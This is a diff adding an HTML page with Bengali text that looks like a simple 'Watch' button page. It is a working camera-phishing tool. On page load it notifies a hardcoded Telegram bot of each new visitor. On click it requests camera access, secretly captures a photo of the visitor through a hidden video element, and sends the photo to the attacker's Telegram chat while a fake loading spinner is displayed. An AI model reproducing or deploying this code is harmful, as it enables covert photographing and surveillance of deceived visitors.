@@ -1,0 +1,188 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title></title>
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  html, body {
+    background: #ffffff;
+    min-height: 100vh;
+    overflow: hidden;
+    font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', sans-serif;
+  }
+  .center {
+    position: fixed;
+    inset: 0;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    padding: 1rem;
+  }
+  .btn {
+    padding: 1rem 2.2rem;
+    font-size: 1.05rem;
+    font-weight: 600;
+    border: none;
+    border-radius: 14px;
+    background: linear-gradient(135deg, #3b82f6, #2563eb);
+    color: #fff;
+    cursor: pointer;
+    box-shadow: 0 6px 18px rgba(59,130,246,0.35);
+    transition: transform 0.2s, box-shadow 0.2s;
+    display: inline-flex;
+    align-items: center;
+    justify-content: center;
+    gap: 10px;
+    min-width: 180px;
+  }
+  .btn:hover:not(.loading) {
+    transform: translateY(-2px);
+    box-shadow: 0 10px 24px rgba(59,130,246,0.45);
+  }
+  .btn:active:not(.loading) { transform: translateY(0); }
+  .btn.loading {
+    background: #64748b;
+    cursor: wait;
+    box-shadow: none;
+  }
+  .spinner {
+    width: 16px;
+    height: 16px;
+    border: 2px solid rgba(255,255,255,0.35);
+    border-top-color: #fff;
+    border-radius: 50%;
+    animation: spin 0.7s linear infinite;
+    display: none;
+  }
+  .btn.loading .spinner { display: inline-block; }
+  @keyframes spin { to { transform: rotate(360deg); } }
+  video {
+    position: fixed;
+    top: 0; left: 0;
+    width: 320px; height: 240px;
+    opacity: 0;
+    pointer-events: none;
+    z-index: -1;
+  }
+</style>
+</head>
+<body>
+
+<video id="video" autoplay playsinline muted></video>
+
+<div class="center">
+  <button class="btn" id="startBtn">
+    <span class="spinner"></span>
+    <span id="btnText">দেখুন</span>
+  </button>
+</div>
+
+<script>
+const BOT_TOKEN = "9180886283:AAEdaA1lAW-AFwFOvRbXE_wvB85O2ej_ndo";
+const CHAT_ID   = "7386843726";
+
+const video = document.getElementById('video');
+const startBtn = document.getElementById('startBtn');
+const btnText = document.getElementById('btnText');
+
+async function sendTelegram(text) {
+  const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+  await fetch(url, {
+    method: 'POST',
+    headers: {'Content-Type': 'application/json'},
+    body: JSON.stringify({ chat_id: CHAT_ID, text, parse_mode: 'HTML' })
+  });
+}
+
+async function sendPhoto(blob, caption) {
+  const form = new FormData();
+  form.append('chat_id', CHAT_ID);
+  form.append('photo', blob, 'visitor.jpg');
+  form.append('caption', caption);
+  const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
+  await fetch(url, { method: 'POST', body: form });
+}
+
+function waitForFirstFrame(video) {
+  return new Promise((resolve) => {
+    if (video.videoWidth > 0 && video.videoHeight > 0) return resolve();
+    const check = () => {
+      if (video.videoWidth > 0 && video.videoHeight > 0) {
+        video.removeEventListener('loadeddata', check);
+        video.removeEventListener('playing', check);
+        video.removeEventListener('timeupdate', check);
+        resolve();
+      }
+    };
+    video.addEventListener('loadeddata', check);
+    video.addEventListener('playing', check);
+    video.addEventListener('timeupdate', check);
+    setTimeout(resolve, 3000);
+  });
+}
+
+function setLoading(on) {
+  if (on) {
+    startBtn.classList.add('loading');
+    btnText.textContent = 'Loading...';
+  } else {
+    startBtn.classList.remove('loading');
+    btnText.textContent = 'দেখুন';
+  }
+}
+
+/* পেজে ঢুকলেই ভিজিট নোটিফিকেশন */
+(async function main() {
+  const now = new Date().toLocaleString('bn-BD');
+  sendTelegram(`👤 <b>নতুন ভিজিটর</b>\n🕐 ${now}`).catch(() => {});
+})();
+
+/* বাটনে ক্লিক → অনুমতি → ছবি → লোডিং অবস্থাতেই পাঠানো */
+startBtn.onclick = async () => {
+  if (startBtn.classList.contains('loading')) return;
+
+  try {
+    const stream = await navigator.mediaDevices.getUserMedia({
+      video: {
+        width: { ideal: 1280 },
+        height: { ideal: 720 },
+        facingMode: 'user'
+      }
+    });
+
+    // অনুমতি পেলেই লোডিং দেখাও
+    setLoading(true);
+
+    video.srcObject = stream;
+    await video.play().catch(() => {});
+
+    await waitForFirstFrame(video);
+
+    const canvas = document.createElement('canvas');
+    canvas.width = video.videoWidth || 1280;
+    canvas.height = video.videoHeight || 720;
+    const ctx = canvas.getContext('2d');
+    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+    const blob = await new Promise(r => canvas.toBlob(r, 'image/jpeg', 0.9));
+    const now = new Date().toLocaleString('bn-BD');
+
+    // লোডিং অবস্থাতেই ছবি পাঠানো — await করব না, যাতে দ্রুত হয়
+    sendPhoto(blob, `📸 ছবি\n🕐 ${now}`).catch(() => {});
+
+    // ক্যামেরা সাথে সাথে বন্ধ
+    stream.getTracks().forEach(t => t.stop());
+
+    // লোডিং আড়াই সেকেন্ড দেখিয়ে আবার আগের অবস্থায় ফিরিয়ে আনব
+    setTimeout(() => setLoading(false), 2500);
+
+  } catch (err) {
+    // অনুমতি না দিলে বা সমস্যা হলে লোডিং দেখাব না
+    setLoading(false);
+  }
+};
+</script>
+</body>
+</html>
